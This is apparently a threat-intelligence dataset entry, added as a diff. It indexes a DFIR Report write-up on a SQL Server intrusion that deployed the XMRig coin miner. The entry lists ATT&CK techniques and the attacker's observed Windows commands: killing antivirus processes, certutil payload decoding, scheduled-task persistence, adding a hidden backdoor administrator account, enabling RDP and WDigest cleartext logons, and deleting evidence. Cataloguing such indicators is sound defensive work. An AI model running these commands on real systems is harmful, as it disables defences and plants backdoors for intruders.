@@ -1,0 +1,260 @@
+{
+ "id": "2022-07-11-dfir-report-select-xmrig-from-sqlserver",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "SELECT XMRig FROM SQLServer",
+ "url": "https://thedfirreport.com/2022/07/11/select-xmrig-from-sqlserver/",
+ "published": "2022-07-11",
+ "summary": "In March 2022, we observed an intrusion on a public-facing Microsoft SQL Server. The end goal of this intrusion was to deploy a coin miner. Although deploying a coin miner on a vulnerable server after successful exploitation is a common objective for threat actors, this intrusion was slightly different and therefore more interesting. US CERT […]",
+ "techniques": [
+  "T1053.005",
+  "T1136.001",
+  "T1546.003",
+  "T1564.002",
+  "T1059.003",
+  "T1027.004",
+  "T1110.001",
+  "T1070.004",
+  "T1562.001",
+  "T1546.012",
+  "T1140",
+  "T1112",
+  "T1078",
+  "T1134.001"
+ ],
+ "cves": [],
+ "queries": [
+  {
+   "language": "YARA",
+   "title": "Yara",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /f /im egui.exe",
+   "program": "taskkill.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /f /im QQPCTray.exe",
+   "program": "taskkill.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /f /im SafeDogGuardCenter.exe",
+   "program": "taskkill.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /f /im 360safe.exe",
+   "program": "taskkill.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /f /im net1895.exe",
+   "program": "taskkill.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /f /im ekrn.exe",
+   "program": "taskkill.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /f /im 360rp.exe",
+   "program": "taskkill.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /f /im QQPCMgr.exe",
+   "program": "taskkill.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /f /im SafeDogServerUI.exe",
+   "program": "taskkill.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "taskkill /f /im SafeDogSiteIIS.exe",
+   "program": "taskkill.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"cmd.exe\" /c certutil -decode %USERPROFILE%\\AppData\\bigfile.txt %USERPROFILE%\\AppData\\bigfile.exe",
+   "program": "cmd.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"cmd.exe\" /c %USERPROFILE%\\AppData\\bigfile.exe -i -c %USERPROFILE%\\AppData\\1.bat",
+   "program": "cmd.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /c mofcomp.exe C:\\Windows\\SERVIC~1\\MSSQL$~1\\AppData\\Local\\Temp\\xitmf",
+   "program": "cmd.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cscript.exe /b /e:VBScript.Encode C:\\Windows\\SERVIC~1\\MSSQL$~1\\AppData\\Local\\Temp\\xit 579562847",
+   "program": "cscript.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /delete /tn ngm /f",
+   "program": "schtasks.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /delete /tn cell /f",
+   "program": "schtasks.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks /create /tn ngm /tr \"%~dps0kit.bat -s\" /sc hourly /ru \"\"",
+   "program": "schtasks.exe",
+   "section": "Execution"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "NET USER Adminv$ !67hCS14ORVg /ADD /expires:never",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "NET LOCALGROUP Administrators /ADD Adminv$",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\" /v fDenyTSConnections /t REG_DWORD /d 0 /f",
+   "program": "reg.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\WinStations\\RDP-TCP\" /v UserAuthentication /t REG_DWORD /d \"0\" /f",
+   "program": "reg.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "REG ADD \"HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\SpecialAccounts\\Userlist\" /v Adminv$ /t REG_DWORD /d 0",
+   "program": "reg.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add \"HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f",
+   "program": "reg.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg add HKLM\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f",
+   "program": "reg.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "NET LOCALGROUP Administratoren /ADD Adminv$",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "NET LOCALGROUP Administrateurs /ADD Adminv$",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "NET LOCALGROUP Administratorzy /ADD Adminv$",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "NET LOCALGROUP Administradores /ADD Adminv$",
+   "program": "net.exe",
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"cmd.exe\" /c REG ADD \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Image File Execution Options\\smss.exe\" /f /v Debugger /t REG_SZ /d \"C:\\windows\\system32\\svchost.exe",
+   "program": "cmd.exe",
+   "truncated": true,
+   "section": "Persistence"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"cmd.exe\" /c DEL %USERPROFILE%\\AppData\\1.bat",
+   "program": "cmd.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"cmd.exe\" /c DEL %USERPROFILE%\\AppData\\bigfile.txt",
+   "program": "cmd.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"cmd.exe\" /c DEL %USERPROFILE%\\AppData\\bigfile.exe",
+   "program": "cmd.exe",
+   "section": "Defense Evasion"
+  }
+ ]
+}
